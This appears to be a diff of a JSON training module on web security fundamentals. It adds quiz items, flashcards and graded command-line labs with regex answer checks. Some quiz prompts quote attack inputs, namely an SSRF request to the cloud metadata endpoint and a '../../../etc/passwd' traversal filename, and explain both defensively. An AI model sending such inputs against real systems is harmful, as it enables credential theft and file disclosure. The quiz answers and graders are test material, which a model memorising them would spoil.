         "Least privilege only applies to databases"
       ],
@@ -204,7 +204,7 @@
       "prompt": "What is the purpose of the Content-Security-Policy header?",
       "choices": [
         "Encrypts page content",
-        "Limits where browser can load scripts, styles, images from — prevents XSS by blocking execution of injected scripts from external or inline sources",
+        "Limits where browser can load scripts, styles, images from \u2014 prevents XSS by blocking execution of injected scripts from external or inline sources",
         "Controls HTTP version",
         "Prevents CSRF"
       ],
@@ -243,7 +243,7 @@
       "prompt": "What does HSTS (HTTP Strict Transport Security) header do?",
       "choices": [
         "Enables HTTP/2",
-        "Tells the browser: only access this domain over HTTPS for the specified duration — prevents SSL stripping attacks",
+        "Tells the browser: only access this domain over HTTPS for the specified duration \u2014 prevents SSL stripping attacks",
         "Adds basic auth",
         "Controls cookie scope"
       ],
@@ -261,7 +261,7 @@
       "prompt": "Broken Access Control (OWASP A1) example: user with role 'viewer' calls DELETE /users/42. Server deletes user. What was missing?",
       "choices": [
         "Input validation",
-        "Server-side authorisation check — server trusted client-side role without verifying on the server the caller actually has delete permission",
+        "Server-side authorisation check \u2014 server trusted client-side role without verifying on the server the caller actually has delete permission",
         "API rate limiting",
         "TLS"
       ],
@@ -279,7 +279,7 @@
       "prompt": "Why is MD5 unsuitable for password hashing in 2025?",
       "choices": [
         "MD5 creates too many collisions",
-        "MD5 is fast — GPUs can compute billions of MD5 hashes per second, making brute force and rainbow table attacks trivial",
+        "MD5 is fast \u2014 GPUs can compute billions of MD5 hashes per second, making brute force and rainbow table attacks trivial",
         "MD5 is not available in Java",
         "MD5 only works for file checksums"
       ],
@@ -296,7 +296,7 @@
       "prompt": "What is a refresh token in JWT-based auth? Why is it useful?",
       "choices": [
         "A token that never expires",
-        "A long-lived token stored securely that can exchange for new short-lived access tokens without re-login — allows short access token expiry (15 min) without annoying users",
+        "A long-lived token stored securely that can exchange for new short-lived access tokens without re-login \u2014 allows short access token expiry (15 min) without annoying users",
         "A token that refreshes the page",
         "Used only for password reset"
       ],
@@ -314,7 +314,7 @@
       "prompt": "SSRF (Server-Side Request Forgery) attack: attacker sends { url: 'http://169.254.169.254/latest/meta-data/' }. What is the risk?",
       "choices": [
         "XSS via URL",
-        "The server fetches the URL — 169.254.169.254 is the AWS metadata endpoint that returns IAM credentials. Attacker gets your cloud credentials.",
+        "The server fetches the URL \u2014 169.254.169.254 is the AWS metadata endpoint that returns IAM credentials. Attacker gets your cloud credentials.",
         "CSRF attack",
         "SQL injection"
       ],
@@ -331,7 +331,7 @@
       "prompt": "A user uploads an image. Your server saves it to /uploads/. Filename was: '../../../etc/passwd'. What is this attack?",
       "choices": [
         "XSS via filename",
-        "Path traversal — attacker uses ../ to escape the intended directory and overwrite/read sensitive files",
+        "Path traversal \u2014 attacker uses ../ to escape the intended directory and overwrite/read sensitive files",
         "CSRF in form",
         "SQL injection in filename"
       ],
@@ -348,12 +348,12 @@
       "prompt": "Why is it dangerous to log user passwords, even in error logs?",
       "choices": [
         "Logs are too large",
-        "Logs are often stored in plain text, accessible to many engineers and log aggregation services — password in a log = immediate breach of that account, and users reuse passwords",
+        "Logs are often stored in plain text, accessible to many engineers and log aggregation services \u2014 password in a log = immediate breach of that account, and users reuse passwords",
         "Performance impact",
         "GDPR only"
       ],
       "answerIndex": 1,
-      "explanation": "Logs are accessed by many people and systems. A password in a log survives for months. Users reuse passwords — breach one, breach many. Never log: passwords, tokens, private keys, card numbers, SSNs. Mask PII in logs.",
+      "explanation": "Logs are accessed by many people and systems. A password in a log survives for months. Users reuse passwords \u2014 breach one, breach many. Never log: passwords, tokens, private keys, card numbers, SSNs. Mask PII in logs.",
       "tags": [
         "logging",
         "security",
@@ -365,7 +365,7 @@
     {
       "id": "sec-fc1",
       "front": "SQL Injection fix",
-      "back": "Use parameterised queries / prepared statements. Input is NEVER interpreted as SQL — only as data. PreparedStatement in Java, @Query with @Param in Spring, ORM automatically parameterises.",
+      "back": "Use parameterised queries / prepared statements. Input is NEVER interpreted as SQL \u2014 only as data. PreparedStatement in Java, @Query with @Param in Spring, ORM automatically parameterises.",
       "tags": [
         "sql-injection"
       ]
@@ -373,7 +373,7 @@
     {
       "id": "sec-fc2",
       "front": "XSS defense layers",
-      "back": "1. Escape output (< → &lt;) before rendering. 2. HttpOnly cookies (JS can't steal session). 3. Content-Security-Policy header (browser blocks injected scripts). 4. React/Angular escape by default — never use dangerouslySetInnerHTML with user input.",
+      "back": "1. Escape output (< \u2192 &lt;) before rendering. 2. HttpOnly cookies (JS can't steal session). 3. Content-Security-Policy header (browser blocks injected scripts). 4. React/Angular escape by default \u2014 never use dangerouslySetInnerHTML with user input.",
       "tags": [
         "xss",
         "defense"
@@ -381,7 +381,7 @@
     },
     {
       "id": "sec-fc3",
-      "front": "CSRF fix — SameSite cookies",
+      "front": "CSRF fix \u2014 SameSite cookies",
       "back": "Set-Cookie: session=abc; SameSite=Strict. Browser will NOT send this cookie on cross-site requests. Eliminates CSRF for modern browsers. For older: add CSRF token (random value in form, verified server-side).",
       "tags": [
         "csrf"
@@ -389,7 +389,7 @@
     },
     {
       "id": "sec-fc4",
-      "front": "JWT — where to store it",
+      "front": "JWT \u2014 where to store it",
       "back": "HttpOnly cookie: JS cannot read it. Safe from XSS. localStorage: readable by any JS. Vulnerable to XSS. Use HttpOnly + SameSite=Strict cookie. Short access token (15 min) + longer refresh token.",
       "tags": [
         "jwt",
@@ -415,7 +415,7 @@
     },
     {
       "id": "sec-fc7",
-      "front": "OWASP Top 10 — top 3",
+      "front": "OWASP Top 10 \u2014 top 3",
       "back": "A1: Broken Access Control (verify authorisation server-side every request). A3: Injection (parameterise queries, escape output). A7: Auth Failures (bcrypt, account lockout, MFA). These three cover 60%+ of breaches.",
       "tags": [
         "owasp"
@@ -424,7 +424,7 @@
     {
       "id": "sec-fc8",
       "front": "Security Headers must-haves",
-      "back": "HSTS: force HTTPS. CSP: control script/style sources. X-Frame-Options: DENY — prevent clickjacking. X-Content-Type-Options: nosniff. Set these in nginx/Spring Security/Express for every app.",
+      "back": "HSTS: force HTTPS. CSP: control script/style sources. X-Frame-Options: DENY \u2014 prevent clickjacking. X-Content-Type-Options: nosniff. Set these in nginx/Spring Security/Express for every app.",
       "tags": [
         "headers",
         "defense"
@@ -464,6 +464,375 @@
       "Spring Security default CSRF protection works for form-based apps. For JWT APIs, disable CSRF (stateless = no session cookies to forge), add JWT filter instead.",
       "Check OWASP Testing Guide for each feature: https://owasp.org/www-project-testing-guide",
       "Swagger/OpenAPI: mark all endpoints with security schemes. Unauthenticated = 401, Unauthorised = 403."
+    ]
+  },
+  "practice": {
+    "intro": "Practise the universal command-line skills with files themed for Security. Your scratch directory is pre-seeded with Security sample files so every `grep`, `sed`, `awk`, `find`, and pipe you run hits realistic content for Security Fundamentals.  Type `help` in the terminal to list all ~80 commands.",
+    "labs": [
+      {
+        "id": "core-nav",
+        "title": "\ud83e\udded Lab A \u00b7 Find your way around the Security scratch dir",
+        "description": "## Goal\nLearn the core navigation commands while exploring the Security scratch dir.\n\n**Commands:** `pwd`, `ls`, `cd`, `tree`, `stat`, `file`",
+        "setup": {
+          "scratchDir": "/home/student/sec-lab",
+          "files": {
+            "audit.log": "2026-01-01 LOGIN user=alice ip=10.0.0.1 OK\n2026-01-01 LOGIN user=root ip=192.168.1.5 FAIL\nERROR: brute-force attempt\nWARN: weak password reuse\n",
+            "policy.yml": "min_password_length: 14\nmfa_required: true\n# TODO: rotate secrets\n",
+            "README.md": "# Security drills\n\nTODO: harden the stack.\n"
+          }
+        },
+        "challenges": [
+          {
+            "id": "a-pwd",
+            "prompt": "Print the current directory.",
+            "expectCommand": "^pwd$"
+          },
+          {
+            "id": "a-cd",
+            "prompt": "Go to your scratch dir `/home/student/sec-lab`.",
+            "expectFs": {
+              "kind": "cwd",
+              "path": "/home/student/sec-lab"
+            }
+          },
+          {
+            "id": "a-ls",
+            "prompt": "List the files there (`ls`).",
+            "expectCommand": "^ls(\\s.*)?$"
+          },
+          {
+            "id": "a-ls-l",
+            "prompt": "Long listing (`ls -l`).",
+            "expectCommand": "ls\\s+-l"
+          },
+          {
+            "id": "a-tree",
+            "prompt": "Show a tree view of the current directory.",
+            "expectCommand": "^tree(\\s.*)?$"
+          },
+          {
+            "id": "a-stat",
+            "prompt": "Run `stat` on `README.md`.",
+            "expectCommand": "stat\\s+.*README\\.md"
+          },
+          {
+            "id": "a-file",
+            "prompt": "Identify the type of `README.md` with `file`.",
+            "expectCommand": "^file\\s+.*README\\.md"
+          }
+        ]
+      },
+      {
+        "id": "core-files",
+        "title": "\ud83d\udcc1 Lab B \u00b7 Create, copy, move, delete",
+        "description": "## Goal\nManage files & folders in your scratch dir.\n\n**Commands:** `mkdir`, `touch`, `cp`, `mv`, `rm`, `mkdir -p`",
+        "setup": {
+          "scratchDir": "/home/student/sec-lab",
+          "files": {
+            "audit.log": "2026-01-01 LOGIN user=alice ip=10.0.0.1 OK\n2026-01-01 LOGIN user=root ip=192.168.1.5 FAIL\nERROR: brute-force attempt\nWARN: weak password reuse\n",
+            "policy.yml": "min_password_length: 14\nmfa_required: true\n# TODO: rotate secrets\n",
+            "README.md": "# Security drills\n\nTODO: harden the stack.\n"
+          }
+        },
+        "challenges": [
+          {
+            "id": "b-mkdir",
+            "prompt": "Create a directory called `backup` inside `/home/student/sec-lab`.",
+            "expectFs": {
+              "kind": "dirExists",
+              "path": "/home/student/sec-lab/backup"
+            }
+          },
+          {
+            "id": "b-touch",
+            "prompt": "Create an empty file `backup/log.txt`.",
+            "expectFs": {
+              "kind": "fileExists",
+              "path": "/home/student/sec-lab/backup/log.txt"
+            }
+          },
+          {
+            "id": "b-cp",
+            "prompt": "Copy `README.md` to `backup/README.md.bak`.",
+            "expectFs": {
+              "kind": "fileExists",
+              "path": "/home/student/sec-lab/backup/README.md.bak"
+            }
+          },
+          {
+            "id": "b-mv",
+            "prompt": "Rename `backup/log.txt` to `backup/old.log`.",
+            "expectFs": {
+              "kind": "and",
+              "checks": [
+                {
+                  "kind": "fileExists",
+                  "path": "/home/student/sec-lab/backup/old.log"
+                },
+                {
+                  "kind": "fileMissing",
+                  "path": "/home/student/sec-lab/backup/log.txt"
+                }
+              ]
+            }
+          },
+          {
+            "id": "b-rm",
+            "prompt": "Delete `backup/old.log`.",
+            "expectFs": {
+              "kind": "fileMissing",
+              "path": "/home/student/sec-lab/backup/old.log"
+            }
+          },
+          {
+            "id": "b-mkdir-p",
+            "prompt": "Use `mkdir -p` to create nested `backup/2026/may`.",
+            "expectCommand": "mkdir\\s+-p\\s+.*backup\\/2026\\/may"
+          }
+        ]
+      },
+      {
+        "id": "core-read",
+        "title": "\ud83d\udd0d Lab C \u00b7 Read & search Security Fundamentals notes",
+        "description": "## Goal\nView contents and `grep` inside them.\n\n**Commands:** `cat`, `head`, `tail`, `wc`, `grep -i/-n/-c/-r`",
+        "setup": {
+          "scratchDir": "/home/student/sec-lab",
+          "files": {
+            "audit.log": "2026-01-01 LOGIN user=alice ip=10.0.0.1 OK\n2026-01-01 LOGIN user=root ip=192.168.1.5 FAIL\nERROR: brute-force attempt\nWARN: weak password reuse\n",
+            "policy.yml": "min_password_length: 14\nmfa_required: true\n# TODO: rotate secrets\n",
+            "README.md": "# Security drills\n\nTODO: harden the stack.\n"
+          }
+        },
+        "challenges": [
+          {
+            "id": "c-cat",
+            "prompt": "Print `README.md` with `cat`.",
+            "expectCommand": "cat\\s+.*README\\.md"
+          },
+          {
+            "id": "c-cat-n",
+            "prompt": "Print `README.md` WITH line numbers (`cat -n`).",
+            "expectCommand": "cat\\s+-n\\s+.*README\\.md"
+          },
+          {
+            "id": "c-head",
+            "prompt": "First 3 lines of `README.md` (`head -n 3`).",
+            "expectCommand": "head\\s+(-n\\s+)?-?3\\s+.*README\\.md"
+          },
+          {
+            "id": "c-tail",
+            "prompt": "Last 2 lines of `README.md` (`tail -n 2`).",
+            "expectCommand": "tail\\s+(-n\\s+)?-?2\\s+.*README\\.md"
+          },
+          {
+            "id": "c-wc",
+            "prompt": "Count lines of `README.md` (`wc -l`).",
+            "expectCommand": "wc\\s+-l\\s+.*README\\.md"
+          },
+          {
+            "id": "c-grep",
+            "prompt": "Find lines containing `Security` in `README.md`.",
+            "expectCommand": "grep\\s+.*Security.*README\\.md"
+          },
+          {
+            "id": "c-grep-i",
+            "prompt": "Case-insensitive search for `security` recursively (`grep -ri`).",
+            "expectCommand": "grep\\s+-[ri]+\\s+"
+          },
+          {
+            "id": "c-grep-c",
+            "prompt": "Count matches of `Security` in `README.md` with `grep -c`.",
+            "expectCommand": "grep\\s+-c\\s+Security"
+          }
+        ]
+      },
+      {
+        "id": "core-pipe",
+        "title": "\u26a1 Lab D \u00b7 Pipe & transform Security Fundamentals files",
+        "description": "## Goal\nChain commands together.\n\n**Operators:** `|`, `>`, `>>`     **Commands:** `sort`, `uniq`, `cut`, `tr`, `sed`, `awk`, `tee`",
+        "setup": {
+          "scratchDir": "/home/student/sec-lab",
+          "files": {
+            "audit.log": "2026-01-01 LOGIN user=alice ip=10.0.0.1 OK\n2026-01-01 LOGIN user=root ip=192.168.1.5 FAIL\nERROR: brute-force attempt\nWARN: weak password reuse\n",
+            "policy.yml": "min_password_length: 14\nmfa_required: true\n# TODO: rotate secrets\n",
+            "README.md": "# Security drills\n\nTODO: harden the stack.\n"
+          }
+        },
+        "challenges": [
+          {
+            "id": "d-redirect",
+            "prompt": "Write \"Security practice\" into `note.txt` in your scratch dir.",
+            "expectFs": {
+              "kind": "fileContent",
+              "path": "/home/student/sec-lab/note.txt",
+              "matches": "Security"
+            }
+          },
+          {
+            "id": "d-append",
+            "prompt": "Append a second line \"line two\" to that file (`>>`).",
+            "expectFs": {
+              "kind": "fileContent",
+              "path": "/home/student/sec-lab/note.txt",
+              "matches": "line two"
+            }
+          },
+          {
+            "id": "d-pipe",
+            "prompt": "Pipe `cat README.md` into `grep Security`.",
+            "expectCommand": "cat\\s+.*README\\.md\\s*\\|\\s*grep\\s+.*Security"
+          },
+          {
+            "id": "d-sort",
+            "prompt": "Pipe `ls` through `sort -r`.",
+            "expectCommand": "ls(\\s+.*)?\\s*\\|\\s*sort\\s+-r"
+          },
+          {
+            "id": "d-uniq",
+            "prompt": "Pipe `cat README.md | sort | uniq` to dedupe lines.",
+            "expectCommand": "cat.*README\\.md.*\\|\\s*sort.*\\|\\s*uniq"
+          },
+          {
+            "id": "d-cut",
+            "prompt": "Cut the first field of any file using `cut -d`.",
+            "expectCommand": "cut\\s+-d"
+          },
+          {
+            "id": "d-tr",
+            "prompt": "Pipe `README.md` through `tr a-z A-Z` to uppercase it.",
+            "expectCommand": "cat.*README\\.md.*\\|\\s*tr\\s+[a-zA-Z\\-]+"
+          },
+          {
+            "id": "d-sed",
+            "prompt": "Use `sed` to replace `Security` with DONE in `README.md`.",
+            "expectCommand": "sed\\s+(-e\\s+)?[\"']?s/Security/DONE"
+          },
+          {
+            "id": "d-awk",
+            "prompt": "Use `awk` to print the first column of any file (`awk {print $1}`).",
+            "expectCommand": "awk\\s+[\"\\']?\\{print\\s+\\$1\\}"
+          },
+          {
+            "id": "d-tee",
+            "prompt": "Pipe `ls` through `tee files.txt` so it both prints AND saves.",
+            "expectCommand": "ls.*\\|\\s*tee\\s+"
+          }
+        ]
+      },
+      {
+        "id": "core-sys",
+        "title": "\ud83d\udda5 Lab E \u00b7 Security Fundamentals \u00b7 system & tooling tour",
+        "description": "## Goal\nWalk through every other command family.\n\n**Commands:** `ps`, `df`, `du`, `free`, `uptime`, `date`, `id`, `uname`, `chmod`, `tar`, `curl`, `ssh`, `find`, `history`, `which`, `man`, `echo $VAR`, `export`, `alias`",
+        "setup": {
+          "scratchDir": "/home/student/sec-lab",
+          "files": {
+            "audit.log": "2026-01-01 LOGIN user=alice ip=10.0.0.1 OK\n2026-01-01 LOGIN user=root ip=192.168.1.5 FAIL\nERROR: brute-force attempt\nWARN: weak password reuse\n",
+            "policy.yml": "min_password_length: 14\nmfa_required: true\n# TODO: rotate secrets\n",
+            "README.md": "# Security drills\n\nTODO: harden the stack.\n"
+          }
+        },
+        "challenges": [
+          {
+            "id": "e-ps",
+            "prompt": "List processes with `ps`.",
+            "expectCommand": "^ps(\\s.*)?$"
+          },
+          {
+            "id": "e-df",
+            "prompt": "Disk usage with `df`.",
+            "expectCommand": "^df(\\s.*)?$"
+          },
+          {
+            "id": "e-du",
+            "prompt": "Disk usage of `/home/student/sec-lab` (`du`).",
+            "expectCommand": "du\\s+.*\\/home\\/student\\/sec-lab"
+          },
+          {
+            "id": "e-free",
+            "prompt": "Memory with `free`.",
+            "expectCommand": "^free(\\s.*)?$"
+          },
+          {
+            "id": "e-uptime",
+            "prompt": "Show uptime.",
+            "expectCommand": "^uptime$"
+          },
+          {
+            "id": "e-date",
+            "prompt": "Current date.",
+            "expectCommand": "^date$"
+          },
+          {
+            "id": "e-id",
+            "prompt": "Your user id (`id`).",
+            "expectCommand": "^id$"
+          },
+          {
+            "id": "e-uname",
+            "prompt": "Kernel info (`uname -a`).",
+            "expectCommand": "^uname\\s+-a"
+          },
+          {
+            "id": "e-chmod",
+            "prompt": "Chmod `README.md` to 644.",
+            "expectCommand": "chmod\\s+644\\s+.*README\\.md"
+          },
+          {
+            "id": "e-tar",
+            "prompt": "Create a tar.gz of `/home/student/sec-lab` called `bundle.tgz`.",
+            "expectCommand": "tar\\s+-c[vz]*f\\s+bundle\\.tgz"
+          },
+          {
+            "id": "e-curl",
+            "prompt": "Run `curl https://example.com`.",
+            "expectCommand": "^curl\\s+https?:"
+          },
+          {
+            "id": "e-ssh",
+            "prompt": "Run `ssh user@host` (simulated).",
+            "expectCommand": "^ssh\\s+\\S+@\\S+"
+          },
+          {
+            "id": "e-find",
+            "prompt": "Find files named `*.txt` under your scratch dir.",
+            "expectCommand": "find\\s+.*-name\\s+[\"\\']?\\*\\.txt"
+          },
+          {
+            "id": "e-history",
+            "prompt": "Show your command history.",
+            "expectCommand": "^history$"
+          },
+          {
+            "id": "e-which",
+            "prompt": "Find which `grep` you would run.",
+            "expectCommand": "^which\\s+grep"
+          },
+          {
+            "id": "e-man",
+            "prompt": "Open the manual for `find`.",
+            "expectCommand": "^man\\s+find"
+          },
+          {
+            "id": "e-export",
+            "prompt": "Export an env var (`export TOPIC=demo`).",
+            "expectCommand": "^export\\s+TOPIC=",
+            "expectFs": {
+              "kind": "envHas",
+              "name": "TOPIC"
+            }
+          },
+          {
+            "id": "e-echo-var",
+            "prompt": "Echo the TOPIC env var.",
+            "expectCommand": "^echo\\s+\\$TOPIC"
+          },
+          {
+            "id": "e-alias",
+            "prompt": "List aliases.",
+            "expectCommand": "^alias$"
+          }
+        ]
+      }
     ]
   }
 }
